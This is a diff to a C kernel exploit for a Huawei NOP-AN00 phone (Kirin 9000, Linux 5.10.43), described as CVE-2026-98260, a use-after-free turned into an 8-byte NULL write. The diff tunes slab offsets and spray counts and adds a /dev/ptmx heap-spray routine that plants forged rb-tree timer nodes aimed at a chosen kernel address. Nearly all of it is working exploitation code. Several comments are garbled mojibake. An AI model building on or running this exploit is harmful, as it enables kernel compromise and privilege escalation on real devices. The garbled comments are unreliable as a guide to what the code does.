@@ -1,5 +1,5 @@
-/*
- * NOP-AN00 (Kirin 9000, 5.10.43) — CVE-2026-98260 UAF -> 8-byte NULL write.
+﻿/*
+ * NOP-AN00 (Kirin 9000, 5.10.43) 鈥?CVE-2026-98260 UAF -> 8-byte NULL write.
  *
  * Why this file exists
  * --------------------
@@ -109,14 +109,14 @@
 #define SLAB_PAGES 2UL                 /* order-1 */
 #define TIMER_OBJS_PER_SLAB 29
 #define TIMER_STRIDE 0x118UL
-#define TIMER_NODE_OFF 0x78UL
+#define TIMER_NODE_OFF 0x80UL          /* 瀹炴祴锛歱osix_cpu_timer_set 鐢?#0xa0(head)/#0x98(expires) */
 #define CPU_TIMER_HEAD_REL 0x20UL
 
 #define HAMMER_STACK (256 * 1024)
 #define VMA_COUNT 40000
 #define LOCKERS 2
 #define SPRAY_PAGES 6144
-#define PREFILL_MAX 3000
+#define PREFILL_MAX 14000
 #define CHURN 1024
 
 /* the exec window we must land in is a few microseconds wide, so the lockers
@@ -722,11 +722,74 @@ static int g_skb_fds[SKB_MAX_FDS];
 static int g_skb_nfds;
 static int g_skb_sent;
 
+/* ------------------------------------------------------------------------
+ * ptmx 浠嬭川锛?dev/ptmx 鐨?write 钀?tty_buffer = kmalloc(0x18 + size)锛? * 瀹炴祴 size鈭圼180,480] 鎭掕惤 kmalloc-512锛坥rder-2锛屽洖鏀舵椂闈?buddy 鍚堝苟鍚冩帀
+ * 鍒氬綊杩樼殑 posix order-1 椤碉級銆傚璞￠噷鎴戜滑鐨勬暟鎹粠 +0x18 寮€濮嬶紝512B 瀵硅薄
+ * 瀵归〉棣?512 瀵归綈锛屾晠妲藉唴鍋忕Щ鎸?mod 512 鍙栫綉鏍笺€? * ---------------------------------------------------------------------- */
+#define PTMX_HDR 0x18UL
+#define PTMX_OBJ 512UL
+#define PTMX_LEN 480
+
+static void build_payload512(unsigned char *buf, size_t len, uint64_t target)
+{
+    memset(buf, 0, len);
+    for (int k = 0; k < TIMER_OBJS_PER_SLAB; k++) {
+        for (int half = 0; half < 2; half++) {
+            size_t pos = ((size_t)k * TIMER_STRIDE + TIMER_NODE_OFF) % PTMX_OBJ;
+            pos += (size_t)half * PTMX_OBJ;
+            if (pos < PTMX_HDR)
+                continue;
+            {
+                size_t idx = pos - PTMX_HDR;
+                /* rb_erase_cached(node, &ctmr->head->rb_root):
+                 *   pc(node+0x00)=0 && rb_left(node+0x10)=0
+                 *     => tmp=NULL, child=rb_right, parent=NULL
+                 *     => __rb_change_child -> root->rb_node = rb_right
+                 *        i.e. *(u64 *)head = rb_right
+                 *   expires(node+0x18)!=0  鍚﹀垯 cpu_timer_dequeue() 鐩存帴杩斿洖
+                 *   head(node+0x20)=target  鈥斺€?杩欎釜瀛楁浠ュ墠鏍规湰娌″啓 */
+                put64(buf, len, idx + 0x00, 0);         /* pc       */
+                put64(buf, len, idx + 0x08, 0);         /* rb_right */
+                put64(buf, len, idx + 0x10, 0);         /* rb_left  */
+                put64(buf, len, idx + 0x18, 1);         /* expires  */
+                put64(buf, len, idx + 0x20, target);    /* head     */
+            }
+        }
+    }
+}
+
+static int g_ptmx_fds[7000];
+static int g_ptmx_n;
+
+static int ptmx_spray(uint64_t target, int n)
+{
+    unsigned char pl[PTMX_LEN];
+    int ok = 0;
+
+    build_payload512(pl, sizeof pl, target);
+    for (int i = 0; i < n && g_ptmx_n < 7000; i++) {
+        int f = open("/dev/ptmx", O_RDWR | O_NOCTTY);
+        if (f < 0)
+            break;
+        if (write(f, pl, sizeof pl) != (ssize_t)sizeof pl) {
+            close(f);
+            break;
+        }
+        g_ptmx_fds[g_ptmx_n++] = f;
+        ok++;
+    }
+    logf_("  ptmx spray: +%d objects (total %d)\n", ok, g_ptmx_n);
+    return ok;
+}
+
 static int skb_spray(uint64_t target, int nsock, int per)
 {
     unsigned char *pl = malloc(8192);
     size_t alloc = 0;
     int sent = 0;
+
+    if (getenv("PTMX"))
+        return ptmx_spray(target, 4000);
 
     if (!pl)
         return 0;
